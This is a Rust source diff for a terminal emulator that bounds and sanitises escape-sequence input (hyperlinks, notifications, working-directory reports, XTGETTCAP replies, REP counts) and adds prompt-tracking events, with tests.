@@ -140,6 +140,9 @@ pub struct PromptState {
     pub cwd: Option<String>,
     /// OSC 633;E arrived for the command about to run.
     command_fresh: bool,
+    /// The user entered a line at the shell waiting here (`line_entered`)
+    /// and no command has started since: the next one is theirs.
+    entered: bool,
     /// Absolute lines where prompts started, for ⌘↑ / ⌘↓.
     pub marks: Vec<u64>,
 }
@@ -155,6 +158,11 @@ pub enum Event {
     Notify(String, String),
     /// Decoded JSON payload of `OSC 1337 ; ZenteruCompletions=…`.
     Completions(String),
+    /// A command the user entered has started: the first OSC 133;C after
+    /// `Terminal::line_entered`, with its command line. Prompt marks are
+    /// only output, and any program can print them with a command line of
+    /// its choosing; this is the one that belongs in the session's history.
+    Ran(String),
 }
 
 pub struct Terminal {
@@ -189,8 +197,9 @@ pub struct Terminal {
     events: Vec<Event>,
     /// Rows scrolled back from the bottom in the view.
     pub display_offset: usize,
+    /// Hyperlink targets (OSC 8): a cell's `link` is an index here, plus 1.
     links: Vec<Arc<str>>,
-    /// The id of each link in `links`, to find one again without a search.
+    /// The id each target has, so the same one is not stored twice.
     link_ids: HashMap<Arc<str>, u16>,
     parser: Option<Parser>,
     last_char: Option<char>,
@@ -211,9 +220,48 @@ pub struct Terminal {
     pub screen_floor: Option<u64>,
     /// ED 3 erased the scrollback and nothing has been printed since.
     scrollback_just_erased: bool,
+    /// OSC 1337 RemoteHost named another machine: its CurrentDir is not ours.
+    remote_host: bool,
 }
 
 const DEFAULT_SCROLLBACK: usize = 10_000;
+
+/// Capability names answered per XTGETTCAP request; the rest are dropped.
+const MAX_TCAP_NAMES: usize = 64;
+
+/// Hyperlink targets (OSC 8) held at once; a cell names its target by a
+/// 16-bit id, and 0 is "no link".
+const MAX_LINKS: usize = u16::MAX as usize - 1;
+
+/// Longest hyperlink target taken (bytes); what browsers accept.
+const MAX_LINK_LEN: usize = 2083;
+
+/// Replies held for the pty between two reads of them (bytes). A program
+/// asks a handful of questions at a time; past this they go unanswered.
+const MAX_REPLIES: usize = 64 * 1024;
+
+/// Longest command line recorded or looked for (cells on screen, or
+/// characters of an OSC 633;E).
+const MAX_COMMAND: usize = 16 * 1024;
+
+/// Events held for the app between two reads of the queue.
+const MAX_EVENTS: usize = 1024;
+
+/// Of which prompt-phase events: a shell goes through three per command.
+const MAX_PROMPT_EVENTS: usize = 16;
+
+/// Longest working directory (bytes) taken from OSC 7 or CurrentDir.
+const MAX_CWD: usize = 4096;
+
+/// User variables (OSC 1337 SetUserVar) held per session, and the longest
+/// name and value (bytes) taken.
+const MAX_USER_VARS: usize = 256;
+const MAX_VAR_NAME: usize = 128;
+const MAX_VAR_VALUE: usize = 16 * 1024;
+
+/// Longest notification title and body (characters) taken from OSC 9 / 777.
+const MAX_NOTIFY_TITLE: usize = 128;
+const MAX_NOTIFY_BODY: usize = 512;
 
 impl Terminal {
     pub fn new(cols: usize, rows: usize) -> Self {
@@ -265,6 +313,7 @@ impl Terminal {
             generation: 0,
             screen_floor: None,
             scrollback_just_erased: false,
+            remote_host: false,
         }
     }
 
@@ -283,6 +332,13 @@ impl Terminal {
 
     pub fn take_events(&mut self) -> Vec<Event> {
         std::mem::take(&mut self.events)
+    }
+
+    /// The user (or a plugin for them) sent a line to the shell that is
+    /// waiting at its prompt in this terminal: the command that starts
+    /// next is reported as `Event::Ran`.
+    pub fn line_entered(&mut self) {
+        self.prompt.entered = true;
     }
 
     pub fn alt_screen(&self) -> bool {
@@ -395,9 +451,12 @@ impl Terminal {
 
     /// The command line being edited: text from the OSC 133;B mark (or the
     /// start of the cursor's logical line) to the end of that logical line,
-    /// plus the cursor's grapheme index in it.
+    /// plus the cursor's grapheme index in it. Its ends are looked for
+    /// within a long command line's rows of the cursor: marks and wrapping
+    /// come from the output, which can put the mark anywhere and wrap the
+    /// whole scrollback into one line.
     pub fn edit_line(&self) -> (String, usize) {
-        self.edit_line_over(u64::MAX).unwrap_or_default()
+        self.edit_span(self.command_rows(), true).map(|span| self.edit_line_in(span)).unwrap_or_default()
     }
 
     /// `edit_line`, or `None` when the rows the line runs over hold more
@@ -406,19 +465,21 @@ impl Terminal {
     /// under the cursor, no command line, and gathering them takes tens of
     /// milliseconds.
     pub fn edit_line_up_to(&self, max_cells: usize) -> Option<(String, usize)> {
-        self.edit_line_over((max_cells / self.cols) as u64)
+        self.edit_span((max_cells / self.cols) as u64, false).map(|span| self.edit_line_in(span))
     }
 
-    /// `edit_line` if the line runs over at most `max_rows` rows.
-    fn edit_line_over(&self, max_rows: u64) -> Option<(String, usize)> {
+    /// Where the line being edited starts, and the row it ends on. Past
+    /// `max_rows` rows from the cursor an end is no longer looked for: the
+    /// line is `cut` there, or else there is none.
+    fn edit_span(&self, max_rows: u64, cut: bool) -> Option<((u64, usize), u64)> {
         let (cy, cx) = self.cursor_abs();
         let start = match self.prompt.input_start {
-            Some(s) if self.prompt.phase == PromptPhase::Editing && s <= (cy, cx) => s,
+            Some(s) if self.prompt.phase == PromptPhase::Editing && s <= (cy, cx) && !(cut && cy - s.0 > max_rows) => s,
             _ => {
                 let mut l = cy;
-                while l > self.dropped && self.line(l - 1).is_some_and(|r| r.wrapped) {
+                while l > self.dropped && !(cut && cy - l >= max_rows) && self.line(l - 1).is_some_and(|r| r.wrapped) {
                     l -= 1;
-                    if cy - l >= max_rows {
+                    if !cut && cy - l >= max_rows {
                         return None;
                     }
                 }
@@ -426,17 +487,23 @@ impl Terminal {
             }
         };
         let mut end_line = cy;
-        while self.line(end_line).is_some_and(|r| r.wrapped) {
+        while !(cut && end_line - cy >= max_rows) && self.line(end_line).is_some_and(|r| r.wrapped) {
             end_line += 1;
         }
-        if end_line - start.0 >= max_rows {
+        if !cut && end_line - start.0 >= max_rows {
             return None;
         }
-        let before = self.text_range(start, (cy, cx));
+        Some((start, end_line))
+    }
+
+    /// The text of the rows from `start` to the end of row `end_line`, and
+    /// the cursor's grapheme index in it.
+    fn edit_line_in(&self, (start, end_line): ((u64, usize), u64)) -> (String, usize) {
+        let before = self.text_range(start, self.cursor_abs());
         let mut all = self.text_range(start, (end_line, self.cols));
         all.truncate(all.trim_end_matches(' ').len());
         let cursor = zenteru_text::text::grapheme_count(&before);
-        Some((all, cursor))
+        (all, cursor)
     }
 
     /// The text of `edit_line` without the cursor's place in it: counting
@@ -444,37 +511,49 @@ impl Terminal {
     /// who only reads the line (the remembered-password check, on every
     /// change of the screen) has no use for it.
     pub fn edit_text(&self) -> String {
-        self.edit_text_up_to(usize::MAX).unwrap_or_default()
+        self.edit_span(self.command_rows(), true).map(|span| self.edit_text_in(span)).unwrap_or_default()
     }
 
     /// `edit_text`, or `None` when the rows the line runs over hold more
     /// than `max_cells` cells (as `edit_line_up_to`).
     pub fn edit_text_up_to(&self, max_cells: usize) -> Option<String> {
-        let max_rows = (max_cells / self.cols) as u64;
-        let (cy, cx) = self.cursor_abs();
-        let start = match self.prompt.input_start {
-            Some(s) if self.prompt.phase == PromptPhase::Editing && s <= (cy, cx) => s,
-            _ => {
-                let mut l = cy;
-                while l > self.dropped && self.line(l - 1).is_some_and(|r| r.wrapped) {
-                    l -= 1;
-                    if cy - l >= max_rows {
-                        return None;
-                    }
-                }
-                (l, 0)
-            }
-        };
-        let mut end_line = cy;
-        while self.line(end_line).is_some_and(|r| r.wrapped) {
-            end_line += 1;
-        }
-        if end_line - start.0 >= max_rows {
-            return None;
-        }
+        self.edit_span((max_cells / self.cols) as u64, false).map(|span| self.edit_text_in(span))
+    }
+
+    fn edit_text_in(&self, (start, end_line): ((u64, usize), u64)) -> String {
         let mut all = self.text_range(start, (end_line, self.cols));
         all.truncate(all.trim_end_matches(' ').len());
-        Some(all)
+        all
+    }
+
+    /// Put the terminal back into shape after a panic in the middle of
+    /// changing it (`session::contained`): as many rows as the screen
+    /// has, none wider than it, cursor and margins inside it, and a parser
+    /// that starts afresh. What was on screen stays where it can.
+    pub fn recover(&mut self) {
+        let (cols, rows) = (self.cols, self.rows);
+        for grid in [&mut self.primary, &mut self.alt] {
+            grid.truncate(rows);
+            grid.resize(rows, Row::new(cols, &Attrs::default()));
+            grid.iter_mut().for_each(|r| r.resize(cols));
+        }
+        self.scrollback.iter_mut().for_each(|r| r.resize(cols));
+        self.alt_stack.clear();
+        self.cursor.x = self.cursor.x.min(cols - 1);
+        self.cursor.y = self.cursor.y.min(rows - 1);
+        self.cursor.pending_wrap = false;
+        self.top = 0;
+        self.bottom = rows - 1;
+        self.tabs = (0..cols).map(|i| i % 8 == 0).collect();
+        self.display_offset = self.display_offset.min(self.scrollback.len());
+        self.parser = Some(Parser::new());
+        self.responses.clear();
+        self.generation = self.generation.wrapping_add(1);
+    }
+
+    /// Rows a command line of `MAX_COMMAND` cells takes at this width.
+    fn command_rows(&self) -> u64 {
+        (MAX_COMMAND / self.cols).max(1) as u64
     }
 
     pub fn resize(&mut self, cols: usize, rows: usize) {
@@ -633,7 +712,9 @@ impl Terminal {
     fn split_wide(&mut self, y: usize, x: usize) {
         let a = self.erase_attrs();
         let row = &mut self.grid()[y];
-        if x > 0 && x < row.cells.len() && row.cells[x].is_spacer() {
+        // (A spacer whose left neighbour is not wide is wrap padding: the
+        // cell before it belongs to another character.)
+        if x > 0 && x < row.cells.len() && row.cells[x].is_spacer() && row.cells[x - 1].is_wide() {
             row.cells[x - 1] = Cell::blank(&a);
             row.cells[x] = Cell::blank(&a);
         }
@@ -1091,22 +1172,122 @@ impl Terminal {
     }
 
     fn reset(&mut self) {
-        let (c, r, px) = (self.cols, self.rows, self.cell_px);
+        let (c, r, px, limit) = (self.cols, self.rows, self.cell_px, self.scrollback_limit);
         let sb = std::mem::take(&mut self.scrollback);
         let dropped = self.dropped;
         // Answers and events from earlier in the same read are still owed.
         let (responses, events) = (std::mem::take(&mut self.responses), std::mem::take(&mut self.events));
+        // The scrollback is kept, and its cells name their hyperlinks by
+        // id: the table stays with it, or the next link written would
+        // take id 1 and old text would point at it.
+        let links = (std::mem::take(&mut self.links), std::mem::take(&mut self.link_ids));
+        // User variables stay too: the app keeps what it was told of them,
+        // so forgetting them here would make room for as many again.
+        let vars = std::mem::take(&mut self.user_vars);
         // The salt generator carries on: no need to read /dev/urandom again.
         *self = Terminal::seeded(c, r, self.rng);
+        self.user_vars = vars;
         self.scrollback = sb;
+        self.scrollback_limit = limit;
         self.dropped = dropped;
         self.cell_px = px;
         self.responses = responses;
         self.events = events;
+        (self.links, self.link_ids) = links;
+    }
+
+    /// The id of a hyperlink target, new or known; 0 (no link) for what
+    /// is not a URI: too long, or with control characters in it.
+    fn link_id(&mut self, uri: &str) -> u16 {
+        if uri.len() > MAX_LINK_LEN || uri.chars().any(char::is_control) {
+            return 0;
+        }
+        if let Some(&id) = self.link_ids.get(uri) {
+            return id;
+        }
+        if self.links.len() >= MAX_LINKS {
+            self.collect_links();
+        }
+        let uri: Arc<str> = Arc::from(uri);
+        self.links.push(uri.clone());
+        let id = self.links.len() as u16;
+        self.link_ids.insert(uri, id);
+        id
+    }
+
+    /// The link table is full: keep the targets that cells still name,
+    /// under new ids, and free the rest. A cell never comes out naming a
+    /// target other than the one it was written with (emptying the table
+    /// did that: old text then opened whatever was written next). With
+    /// more than half of the table still in use the cells lose their
+    /// links instead, so this stays rare however links are produced.
+    fn collect_links(&mut self) {
+        let mut used = vec![false; self.links.len() + 1];
+        self.each_link(|id| {
+            if let Some(u) = used.get_mut(*id as usize) {
+                *u = true;
+            }
+        });
+        let keep = used.iter().filter(|u| **u).count() <= MAX_LINKS / 2;
+        let mut remap = vec![0u16; used.len()];
+        self.link_ids.clear();
+        for (i, uri) in std::mem::take(&mut self.links).into_iter().enumerate() {
+            if keep && used[i + 1] {
+                self.links.push(uri.clone());
+                remap[i + 1] = self.links.len() as u16;
+                self.link_ids.insert(uri, self.links.len() as u16);
+            }
+        }
+        self.each_link(|id| *id = remap.get(*id as usize).copied().unwrap_or(0));
+    }
+
+    /// Every place a hyperlink id is held: cells on and off screen, and
+    /// the attributes text is written with.
+    fn each_link(&mut self, mut f: impl FnMut(&mut u16)) {
+        let rows = self.scrollback.iter_mut().chain(&mut self.primary).chain(&mut self.alt).chain(self.alt_stack.iter_mut().flat_map(|a| a.rows.iter_mut()));
+        for cell in rows.flat_map(|r| r.cells.iter_mut()) {
+            if cell.link != 0 {
+                f(&mut cell.link);
+            }
+        }
+        let cursors = [&mut self.cursor].into_iter().chain(self.saved.iter_mut().map(|s| &mut s.cursor)).chain(self.alt_stack.iter_mut().flat_map(|a| [&mut a.cursor, &mut a.saved.cursor]));
+        for c in cursors {
+            f(&mut c.attrs.link);
+        }
     }
 
     fn respond(&mut self, s: &str) {
-        self.responses.extend_from_slice(s.as_bytes());
+        // Whole replies or none: half of one would leave a string open.
+        if self.responses.len() + s.len() <= MAX_REPLIES {
+            self.responses.extend_from_slice(s.as_bytes());
+        }
+    }
+
+    /// Queue an event for the app. The queue is read once a tick, or not
+    /// for a while (a modal dialog, a window being dragged), and output
+    /// can raise events as fast as it arrives: it holds a bounded number,
+    /// and one each of the kinds of which only the latest counts.
+    fn event(&mut self, e: Event) {
+        match &e {
+            Event::Bell if matches!(self.events.last(), Some(Event::Bell)) => return,
+            Event::Title(_) => self.events.retain(|x| !matches!(x, Event::Title(_))),
+            Event::Cwd(_) => self.events.retain(|x| !matches!(x, Event::Cwd(_))),
+            Event::Clipboard(_) => self.events.retain(|x| !matches!(x, Event::Clipboard(_))),
+            // The first answers whoever waits for it; a later one has nobody.
+            Event::Completions(_) if self.events.iter().any(|x| matches!(x, Event::Completions(_))) => return,
+            // The app passes each phase change on to plugins together with
+            // the command line, so ten bytes of mark become kilobytes of
+            // event. A flood of marks keeps only its last few changes.
+            Event::Prompt(_) if self.events.iter().filter(|x| matches!(x, Event::Prompt(_))).count() >= MAX_PROMPT_EVENTS => {
+                if let Some(first) = self.events.iter().position(|x| matches!(x, Event::Prompt(_))) {
+                    self.events.remove(first);
+                }
+            }
+            _ => {}
+        }
+        if self.events.len() < MAX_EVENTS {
+            self.events.push(e);
+        }
     }
 
     fn set_mode(&mut self, private: bool, mode: u16, on: bool) {
@@ -1281,8 +1462,8 @@ impl Terminal {
         let (num, rest) = s.split_once(';').unwrap_or((&s, ""));
         match num {
             "0" | "2" => {
-                self.title = rest.chars().take(256).collect();
-                self.events.push(Event::Title(self.title.clone()));
+                self.title = plain_text(rest, 256);
+                self.event(Event::Title(self.title.clone()));
             }
             "1" => {}
             "4" => {
@@ -1302,41 +1483,39 @@ impl Terminal {
                 }
             }
             "7" => {
-                // file://host/path, percent-encoded.
-                let path = rest.strip_prefix("file://").map(|r| r.find('/').map_or("", |i| &r[i..])).unwrap_or(rest);
-                let path = percent_decode(path);
-                self.prompt.cwd = Some(path.clone());
-                self.events.push(Event::Cwd(path));
+                // file://host/path, percent-encoded. A folder on another
+                // host (the remote shell's, over ssh) is not this
+                // session's: new tabs would start in the local folder of
+                // that name, and paths on screen be looked up there.
+                let (host, path) = match rest.strip_prefix("file://") {
+                    Some(r) => r.find('/').map_or((r, ""), |i| (&r[..i], &r[i..])),
+                    None => ("", rest),
+                };
+                if is_local_host(host) && !path.is_empty() && path.len() <= MAX_CWD {
+                    let path = percent_decode(path);
+                    self.prompt.cwd = Some(path.clone());
+                    self.event(Event::Cwd(path));
+                } else {
+                    // Whoever reports now is not a shell of this machine
+                    // (or this machine has changed its name under a shell
+                    // that still uses the old one): the last report no
+                    // longer says where the session is. Without one, the
+                    // kernel is asked (`Session::cwd`).
+                    self.prompt.cwd = None;
+                }
             }
             "8" => {
                 // OSC 8 ; params ; uri
                 let uri = rest.split_once(';').map_or("", |(_, u)| u);
-                if uri.is_empty() {
-                    self.cursor.attrs.link = 0;
-                } else {
-                    let id = match self.link_ids.get(uri) {
-                        Some(&id) => id,
-                        None => {
-                            if self.links.len() >= u16::MAX as usize - 1 {
-                                self.links.clear();
-                                self.link_ids.clear();
-                            }
-                            let uri: Arc<str> = uri.into();
-                            self.links.push(uri.clone());
-                            self.link_ids.insert(uri, self.links.len() as u16);
-                            self.links.len() as u16
-                        }
-                    };
-                    self.cursor.attrs.link = id;
-                }
+                self.cursor.attrs.link = if uri.is_empty() { 0 } else { self.link_id(uri) };
             }
-            "9" => self.events.push(Event::Notify(String::new(), rest.to_string())),
+            "9" => self.event(Event::Notify(String::new(), plain_text(rest, MAX_NOTIFY_BODY))),
             "777" => {
                 let mut it = rest.splitn(3, ';');
                 if it.next() == Some("notify") {
-                    let t = it.next().unwrap_or("").to_string();
-                    let b = it.next().unwrap_or("").to_string();
-                    self.events.push(Event::Notify(t, b));
+                    let t = plain_text(it.next().unwrap_or(""), MAX_NOTIFY_TITLE);
+                    let b = plain_text(it.next().unwrap_or(""), MAX_NOTIFY_BODY);
+                    self.event(Event::Notify(t, b));
                 }
             }
             "10" | "11" | "12" => {
@@ -1374,7 +1553,7 @@ impl Terminal {
                 if let Some((_, b64)) = rest.split_once(';') {
                     if b64 != "?" {
                         if let Some(bytes) = base64::decode(b64) {
-                            self.events.push(Event::Clipboard(String::from_utf8_lossy(&bytes).into_owned()));
+                            self.event(Event::Clipboard(String::from_utf8_lossy(&bytes).into_owned()));
                         }
                     }
                 }
@@ -1384,7 +1563,7 @@ impl Terminal {
                 // VS Code shell integration: E;<commandline>
                 if let Some(cmd) = rest.strip_prefix("E;") {
                     let cmd = cmd.split(';').next().unwrap_or("");
-                    self.prompt.command = Some(unescape_633(cmd));
+                    self.prompt.command = Some(unescape_633(cmd).chars().take(MAX_COMMAND).collect());
                     self.prompt.command_fresh = true;
                 } else {
                     self.shell_mark(rest);
@@ -1394,16 +1573,30 @@ impl Terminal {
                 if let Some(v) = rest.strip_prefix("SetUserVar=") {
                     if let Some((name, b64)) = v.split_once('=') {
                         let value = base64::decode(b64).map(|b| String::from_utf8_lossy(&b).into_owned()).unwrap_or_default();
-                        self.user_vars.retain(|(n, _)| n != name);
-                        self.user_vars.push((name.to_string(), value.clone()));
-                        self.events.push(Event::UserVar(name.to_string(), value));
+                        // So many names, each short plain text with a value
+                        // of a few kilobytes; a known name can change.
+                        let known = self.user_vars.iter().position(|(n, _)| n == name);
+                        let fits = name.len() <= MAX_VAR_NAME && !name.chars().any(char::is_control) && value.len() <= MAX_VAR_VALUE;
+                        if fits && (known.is_some() || self.user_vars.len() < MAX_USER_VARS) {
+                            if let Some(i) = known {
+                                self.user_vars.remove(i);
+                            }
+                            self.user_vars.push((name.to_string(), value.clone()));
+                            self.event(Event::UserVar(name.to_string(), value));
+                        }
                     }
-                } else if let Some(p) = rest.strip_prefix("CurrentDir=") {
+                } else if let Some(h) = rest.strip_prefix("RemoteHost=") {
+                    // iTerm2's integration: user@host, sent with CurrentDir.
+                    self.remote_host = !is_local_host(h.rsplit('@').next().unwrap_or(""));
+                    if self.remote_host {
+                        self.prompt.cwd = None;
+                    }
+                } else if let Some(p) = rest.strip_prefix("CurrentDir=").filter(|p| !self.remote_host && p.len() <= MAX_CWD) {
                     self.prompt.cwd = Some(p.to_string());
-                    self.events.push(Event::Cwd(p.to_string()));
+                    self.event(Event::Cwd(p.to_string()));
                 } else if let Some(b64) = rest.strip_prefix("ZenteruCompletions=") {
                     if let Some(bytes) = base64::decode(b64) {
-                        self.events.push(Event::Completions(String::from_utf8_lossy(&bytes).into_owned()));
+                        self.event(Event::Completions(String::from_utf8_lossy(&bytes).into_owned()));
                     }
                 }
             }
@@ -1434,30 +1627,39 @@ impl Terminal {
             "B" => {
                 self.prompt.phase = PromptPhase::Editing;
                 self.prompt.input_start = Some(self.cursor_abs());
-                self.events.push(Event::Prompt(PromptPhase::Editing));
+                self.event(Event::Prompt(PromptPhase::Editing));
             }
             "C" => {
                 self.prompt.exit_status = None;
-                if !self.prompt.command_fresh {
+                // (Once per command: a second C with no prompt in between
+                // has no new command line to record.)
+                if !self.prompt.command_fresh && self.prompt.phase != PromptPhase::Running {
                     self.prompt.command = None;
                     if let Some(start) = self.prompt.input_start {
                         // The cursor has moved past the command line; take
                         // the logical line(s) from the input start.
+                        // (as far as a long command line goes, no further:
+                        // the mark may be far up, with anything below it)
                         let mut end = start.0;
-                        while self.line(end).is_some_and(|r| r.wrapped) {
+                        while end - start.0 < self.command_rows() && self.line(end).is_some_and(|r| r.wrapped) {
                             end += 1;
                         }
                         let t = self.text_range(start, (end, self.cols));
-                        self.prompt.command = Some(t.trim_end().to_string());
+                        self.prompt.command = Some(t.trim_end().chars().take(MAX_COMMAND).collect());
+                    }
+                }
+                if std::mem::take(&mut self.prompt.entered) {
+                    if let Some(c) = self.prompt.command.clone().filter(|c| !c.is_empty()) {
+                        self.event(Event::Ran(c));
                     }
                 }
                 self.prompt.phase = PromptPhase::Running;
-                self.events.push(Event::Prompt(PromptPhase::Running));
+                self.event(Event::Prompt(PromptPhase::Running));
             }
             "D" => {
                 self.prompt.exit_status = parts.next().and_then(|s| s.parse().ok());
                 self.prompt.phase = PromptPhase::Finished;
-                self.events.push(Event::Prompt(PromptPhase::Finished));
+                self.event(Event::Prompt(PromptPhase::Finished));
             }
             _ => {}
         }
@@ -1484,6 +1686,12 @@ impl Terminal {
 
 impl Perform for Terminal {
     fn print(&mut self, c: char) {
+        // C1 controls (U+0080..U+009F, two bytes in UTF-8) are not acted
+        // on, and they are not text either: on screen they would be
+        // invisible cells that every copy of the text carries along.
+        if ('\u{80}'..='\u{9f}').contains(&c) {
+            return;
+        }
         self.print_char(c);
     }
 
@@ -1493,7 +1701,7 @@ impl Perform for Terminal {
 
     fn execute(&mut self, b: u8) {
         match b {
-            0x07 => self.events.push(Event::Bell),
+            0x07 => self.event(Event::Bell),
             0x08 => {
                 if self.cursor.pending_wrap {
                     self.cursor.pending_wrap = false;
@@ -1586,7 +1794,15 @@ impl Perform for Terminal {
             }
             ([], 'b') => {
                 if let Some(c) = self.last_char {
-                    let mut left = n(0).min(65535);
+                    // Past a screenful, every further row of copies only
+                    // scrolls an identical row away: the screen and the
+                    // cursor repeat with each row's worth. So a huge
+                    // count costs a screenful and the remainder, not
+                    // 65535 cells written for nine bytes of output.
+                    let per_row = (self.cols / char_width(c).max(1)).max(1);
+                    let screenful = per_row * self.rows;
+                    let n = n(0);
+                    let mut left = if n > screenful { screenful + (n - screenful) % per_row } else { n };
                     if (' '..='~').contains(&c) {
                         // As a run of text, a stretch of the row at a time.
                         let run = [c as u8; 256];
@@ -1627,6 +1843,9 @@ impl Perform for Terminal {
             ([], 'n') => match p.raw(0).unwrap_or(0) {
                 5 => self.respond("\x1b[0n"),
                 6 => {
+                    // The cursor can sit above the top margin with origin
+                    // mode on (restored there, or handed back by a nested
+                    // alternate screen): that is row 1, not an underflow.
                     let y = if self.modes.origin { self.cursor.y.saturating_sub(self.top) } else { self.cursor.y };
                     let r = format!("\x1b[{};{}R", y + 1, self.cursor.x + 1);
                     self.respond(&r)
@@ -1693,7 +1912,7 @@ impl Perform for Terminal {
                 23 => {
                     if let Some(t) = self.title_stack.pop() {
                         self.title = t.clone();
-                        self.events.push(Event::Title(t));
+                        self.event(Event::Title(t));
                     }
                 }
                 _ => {}
@@ -1749,9 +1968,19 @@ impl Perform for Terminal {
             }
             ([b'+'], 'q') => {
                 // XTGETTCAP: answer the few that matter, refuse the rest.
+                // The reply names the capability it is about, and it is
+                // read by whatever has the tty next (the shell, after
+                // `cat file`): a name is echoed only when it is hex digits,
+                // as every real request is. Anything else gets the bare
+                // refusal, so no byte of the request comes back as typing.
                 let mut out = String::new();
-                for name in data.split(|&b| b == b';') {
-                    let n = hex_decode(name).unwrap_or_default();
+                for name in data.split(|&b| b == b';').take(MAX_TCAP_NAMES) {
+                    let hex = !name.is_empty() && name.len() % 2 == 0 && name.len() <= 64 && name.iter().all(u8::is_ascii_hexdigit);
+                    let Some(name) = std::str::from_utf8(name).ok().filter(|_| hex) else {
+                        out.push_str("\x1bP0+r\x1b\\");
+                        continue;
+                    };
+                    let n = hex_decode(name.as_bytes()).unwrap_or_default();
                     let v = match n.as_str() {
                         "TN" | "name" => Some("xterm-256color".to_string()),
                         "Co" | "colors" => Some("256".to_string()),
@@ -1759,19 +1988,8 @@ impl Perform for Terminal {
                         _ => None,
                     };
                     match v {
-                        Some(v) => out.push_str(&format!(
-                            "\x1bP1+r{}={}\x1b\\",
-                            String::from_utf8_lossy(name),
-                            hex_encode(&v)
-                        )),
-                        // The refusal names what was asked for, and it goes
-                        // to whatever reads the tty next, as if typed. A
-                        // name is hex digits; one that isn't (a newline and
-                        // a command line, say) is not sent back.
-                        None => {
-                            let name = if name.iter().all(u8::is_ascii_hexdigit) { String::from_utf8_lossy(name) } else { "".into() };
-                            out.push_str(&format!("\x1bP0+r{name}\x1b\\"));
-                        }
+                        Some(v) => out.push_str(&format!("\x1bP1+r{name}={}\x1b\\", hex_encode(&v))),
+                        None => out.push_str(&format!("\x1bP0+r{name}\x1b\\")),
                     }
                 }
                 self.respond(&out);
@@ -1834,8 +2052,11 @@ fn rgb_spec((r, g, b): (u8, u8, u8)) -> String {
 
 /// `rgb:rr/gg/bb` (1–4 hex digits each) or `#rrggbb`.
 fn parse_color(s: &str) -> Option<(u8, u8, u8)> {
+    // Hex digits only, and no more of them than the format has: a longer
+    // component overflowed the scaling below.
+    let hex = |h: &str, max: usize| (1..=max).contains(&h.len()) && h.bytes().all(|b| b.is_ascii_hexdigit());
     if let Some(h) = s.strip_prefix('#') {
-        if h.len() == 6 {
+        if h.len() == 6 && hex(h, 6) {
             let v = u32::from_str_radix(h, 16).ok()?;
             return Some(((v >> 16) as u8, (v >> 8) as u8, v as u8));
         }
@@ -1843,11 +2064,23 @@ fn parse_color(s: &str) -> Option<(u8, u8, u8)> {
     }
     let body = s.strip_prefix("rgb:")?;
     let mut it = body.split('/').map(|c| {
-        let v = u32::from_str_radix(c, 16).ok()?;
-        let max = (1u32 << (4 * c.len().clamp(1, 4))) - 1;
+        let v = u32::from_str_radix(c, 16).ok().filter(|_| hex(c, 4))?;
+        let max = (1u32 << (4 * c.len())) - 1;
         Some((v * 255 / max) as u8)
     });
     Some((it.next()??, it.next()??, it.next()??))
+}
+
+/// Is `host` (of an OSC 7 URL, or RemoteHost) this machine? No host and
+/// localhost are; otherwise it has to be the name shells here report.
+fn is_local_host(host: &str) -> bool {
+    host.is_empty() || host.eq_ignore_ascii_case("localhost") || host.eq_ignore_ascii_case(&crate::pty::hostname())
+}
+
+/// Text from an escape sequence that is shown outside the grid: at most
+/// `max` characters, none of them a control character.
+fn plain_text(s: &str, max: usize) -> String {
+    s.chars().filter(|c| !c.is_control()).take(max).collect()
 }
 
 fn percent_decode(s: &str) -> String {
@@ -2069,6 +2302,11 @@ fn line_cells(row: Row, cursor: Option<usize>, old_cols: usize) -> (Vec<Cell>, O
         }
     } else {
         let mut used = cells.iter().rposition(|c| !c.is_blank()).map_or(0, |i| i + 1);
+        // A zenkaku character that ends the line keeps its second half
+        // (a spacer counts as blank).
+        if used > 0 && cells[used - 1].is_wide() && cells.get(used).is_some_and(Cell::is_spacer) {
+            used += 1;
+        }
         if let Some(x) = cursor {
             // Blanks up to the cursor stay (a cursor saved at another size
             // can be past the margin: the row never was).
@@ -2153,6 +2391,10 @@ fn history_row(row: &mut Row) -> Row {
 }
 
 #[cfg(test)]
+#[path = "term_fuzz.rs"]
+mod fuzz;
+
+#[cfg(test)]
 mod tests {
     use super::*;
 
@@ -2189,6 +2431,11 @@ mod tests {
                 }
             } else {
                 let mut used = cells.iter().rposition(|c| !c.is_blank()).map_or(0, |i| i + 1);
+                // A zenkaku character that ends the line keeps its second
+                // half (a spacer counts as blank).
+                if used > 0 && cells[used - 1].is_wide() && cells.get(used).is_some_and(Cell::is_spacer) {
+                    used += 1;
+                }
                 if is_cursor_row {
                     // Blanks up to the cursor stay (a cursor saved at another
                     // size can be past the margin: the row never was).
@@ -2372,12 +2619,12 @@ mod tests {
     fn osc7_percent_signs_that_are_not_escapes() {
         // A folder called 100%한글: the two bytes after the % are part of a
         // character, not hex digits.
-        let t = term(20, 2, "\x1b]7;file://host/tmp/100%한글\x07");
+        let t = term(20, 2, "\x1b]7;file://localhost/tmp/100%한글\x07");
         assert_eq!(t.prompt.cwd.as_deref(), Some("/tmp/100%한글"));
-        let t = term(20, 2, "\x1b]7;file://host/a%20b%25c%2\x07");
+        let t = term(20, 2, "\x1b]7;file://localhost/a%20b%25c%2\x07");
         assert_eq!(t.prompt.cwd.as_deref(), Some("/a b%c%2"));
         // A sign is not a hex digit.
-        let t = term(20, 2, "\x1b]7;file://host/a%+5b\x07");
+        let t = term(20, 2, "\x1b]7;file://localhost/a%+5b\x07");
         assert_eq!(t.prompt.cwd.as_deref(), Some("/a%+5b"));
     }
 
@@ -2736,9 +2983,9 @@ mod tests {
     fn cwd_with_a_percent_sign_before_a_wide_character() {
         // The shell integration reports the folder with only its spaces
         // encoded: a % in its name arrives as it is.
-        let t = term(20, 2, "\x1b]7;file://host/tmp/100%완료\x07");
+        let t = term(20, 2, "\x1b]7;file://localhost/tmp/100%완료\x07");
         assert_eq!(t.prompt.cwd.as_deref(), Some("/tmp/100%완료"));
-        let t = term(20, 2, "\x1b]7;file://host/a%20b%2F%a한%+f%4\x07");
+        let t = term(20, 2, "\x1b]7;file://localhost/a%20b%2F%a한%+f%4\x07");
         assert_eq!(t.prompt.cwd.as_deref(), Some("/a b/%a한%+f%4"));
     }
 
@@ -2754,5 +3001,403 @@ mod tests {
     fn dec_graphics_charset() {
         let t = term(10, 1, "\x1b(0lqk\x1b(B");
         assert_eq!(lines(&t)[0], "┌─┐");
+    }
+
+    /// Replies go to whatever reads the tty next: after `cat file` that is the
+    /// shell's line editor. They may hold ESC and printable ASCII, nothing
+    /// that a line editor would act on by itself (CR, LF, other controls).
+    fn inert(reply: &[u8]) -> bool {
